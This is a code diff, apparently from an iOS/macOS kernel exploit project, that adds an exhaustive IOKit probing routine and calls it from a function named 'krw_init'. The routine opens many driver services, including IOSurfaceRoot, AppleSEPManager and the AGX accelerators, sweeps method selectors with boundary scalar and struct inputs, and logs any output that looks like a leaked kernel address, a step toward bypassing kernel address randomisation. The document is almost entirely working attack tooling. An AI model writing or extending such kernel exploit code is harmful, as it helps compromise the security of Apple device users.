@@ -23,6 +23,11 @@
 #define OBSERVER_DEEP_PROBE_ENABLED 1
 #endif
 
+/* Genisletilmis IOKit servis, tip, secici ve sinir degeri taramasi (0 = kapali, 1 = acik) */
+#ifndef OBSERVER_EXHAUSTIVE_SCAN_ENABLED
+#define OBSERVER_EXHAUSTIVE_SCAN_ENABLED 1
+#endif
+
 extern mach_port_t bootstrap_port;
 extern kern_return_t bootstrap_look_up(mach_port_t bp, const char *service_name, mach_port_t *sp);
 
@@ -355,6 +360,136 @@ static uint64_t agx_map_sid(uint32_t sid,
     if (out_ac) *out_ac = ac;
     return ga;
 }
+
+#if OBSERVER_EXHAUSTIVE_SCAN_ENABLED
+static void probe_all_services_exhaustive(void) {
+    const char *svcList[] = {
+        "IOSurfaceRoot",
+        "IOMobileFramebuffer",
+        "AppleJPEGDriver",
+        "AppleAVE2Driver",
+        "AppleH13CamIn",
+        "AppleSPU",
+        "AppleSEPManager",
+        "IOHIDSystem",
+        "AGXAcceleratorG14",
+        "AGXAcceleratorG14P",
+        "AGXAccelerator",
+        "IOAccelerator"
+    };
+
+    uint64_t scalarSweep[] = {
+        0ULL,
+        1ULL,
+        2ULL,
+        4ULL,
+        8ULL,
+        0x10ULL,
+        0x1000ULL,
+        0x10000ULL,
+        0x40000000ULL,
+        0xFFFFFFFFULL,
+        0xFFFFFF8000000000ULL,
+        0xFFFFFFFFFFFFFFFFULL
+    };
+
+    size_t structSizes[] = { 0, 8, 16, 64, 256 };
+    uint32_t loggedHits = 0;
+    const uint32_t maxLoggedHits = 60;
+
+    for (size_t i = 0; i < sizeof(svcList) / sizeof(svcList[0]); i++) {
+        io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching(svcList[i]));
+        if (!svc) {
+            observer_log(@"[AllProbe:svc=%s] bulunamadi", svcList[i]);
+            continue;
+        }
+
+        for (uint32_t openType = 0; openType <= 4; openType++) {
+            io_connect_t conn = 0;
+            kern_return_t okr = IOServiceOpen(svc, mach_task_self(), openType, &conn);
+            if (okr != KERN_SUCCESS || !conn) continue;
+
+            for (uint32_t sel = 0; sel <= 64; sel++) {
+                for (size_t si = 0; si < sizeof(scalarSweep) / sizeof(scalarSweep[0]); si++) {
+                    uint64_t scIn[2] = { scalarSweep[si], (si + 1 < sizeof(scalarSweep) / sizeof(scalarSweep[0])) ? scalarSweep[si + 1] : 0ULL };
+                    uint64_t scOut[4] = {0};
+                    uint32_t scOutCnt = 4;
+                    uint8_t stOut[128] = {0};
+                    size_t stSz = sizeof(stOut);
+
+                    kern_return_t kr = IOConnectCallMethod(conn, sel, scIn, 2, NULL, 0,
+                                                           scOut, &scOutCnt, stOut, &stSz);
+
+                    uint64_t w0 = 0, w1 = 0;
+                    memcpy(&w0, stOut + 0, sizeof(w0));
+                    memcpy(&w1, stOut + 8, sizeof(w1));
+
+                    uint64_t kvaHit = extract_kva_candidate(scOut[0]);
+                    if (!kvaHit) kvaHit = extract_kva_candidate(scOut[1]);
+                    if (!kvaHit) kvaHit = extract_kva_candidate(w0);
+                    if (!kvaHit) kvaHit = extract_kva_candidate(w1);
+
+                    bool nonZero = (scOut[0] != 0 || scOut[1] != 0 || w0 != 0 || w1 != 0);
+                    bool notableKr = (kr != (kern_return_t)0xe00002c2 &&
+                                      kr != (kern_return_t)0xe00002bc &&
+                                      kr != (kern_return_t)0xe00002c7);
+
+                    if (kvaHit != 0 || ((notableKr || nonZero) && loggedHits < maxLoggedHits)) {
+                        loggedHits++;
+                        observer_log(@"[AllProbe:%s:t=%u:sel=%u:sc=0x%llx] kr=0x%x scOut=[0x%llx,0x%llx] w=[0x%llx,0x%llx] kva=0x%llx",
+                                     svcList[i], openType, sel,
+                                     (unsigned long long)scalarSweep[si],
+                                     kr, scOut[0], scOut[1], w0, w1, (unsigned long long)kvaHit);
+                    }
+                }
+
+                for (size_t zi = 0; zi < sizeof(structSizes) / sizeof(structSizes[0]); zi++) {
+                    size_t sz = structSizes[zi];
+                    uint8_t *bufIn = (sz > 0) ? calloc(1, sz) : NULL;
+                    if (bufIn && sz >= 8) {
+                        *(uint64_t *)bufIn = 0x1ULL;
+                    }
+
+                    uint64_t scOut[2] = {0};
+                    uint32_t scOutCnt = 2;
+                    uint8_t stOut[128] = {0};
+                    size_t stSz = sizeof(stOut);
+
+                    kern_return_t kr = IOConnectCallMethod(conn, sel, NULL, 0, bufIn, sz,
+                                                           scOut, &scOutCnt, stOut, &stSz);
+                    free(bufIn);
+
+                    uint64_t w0 = 0, w1 = 0;
+                    memcpy(&w0, stOut + 0, sizeof(w0));
+                    memcpy(&w1, stOut + 8, sizeof(w1));
+
+                    uint64_t kvaHit = extract_kva_candidate(scOut[0]);
+                    if (!kvaHit) kvaHit = extract_kva_candidate(w0);
+                    if (!kvaHit) kvaHit = extract_kva_candidate(w1);
+
+                    bool nonZero = (scOut[0] != 0 || w0 != 0 || w1 != 0);
+                    bool notableKr = (kr != (kern_return_t)0xe00002c2 &&
+                                      kr != (kern_return_t)0xe00002bc &&
+                                      kr != (kern_return_t)0xe00002c7);
+
+                    if (kvaHit != 0 || ((notableKr || nonZero) && loggedHits < maxLoggedHits)) {
+                        loggedHits++;
+                        observer_log(@"[AllProbe:%s:t=%u:sel=%u:stIn=%zu] kr=0x%x sc0=0x%llx w=[0x%llx,0x%llx] kva=0x%llx",
+                                     svcList[i], openType, sel, sz,
+                                     kr, scOut[0], w0, w1, (unsigned long long)kvaHit);
+                    }
+                }
+            }
+
+            IOServiceClose(conn);
+        }
+
+        IOObjectRelease(svc);
+    }
+
+    observer_log(@"[AllProbe] tarama tamamlandi (toplam loggedHits=%u).", loggedHits);
+}
+#endif
 
 #if OBSERVER_DEEP_PROBE_ENABLED
 static void probe_agx_type1_selectors_and_cmds(uint32_t sampleSid) {
@@ -766,6 +901,10 @@ int krw_init(void) {
     }
 
     probe_alt_service_queries();
+
+#if OBSERVER_EXHAUSTIVE_SCAN_ENABLED
+    probe_all_services_exhaustive();
+#endif
 
     io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching("IOSurfaceRoot"));
     if (!svc) {
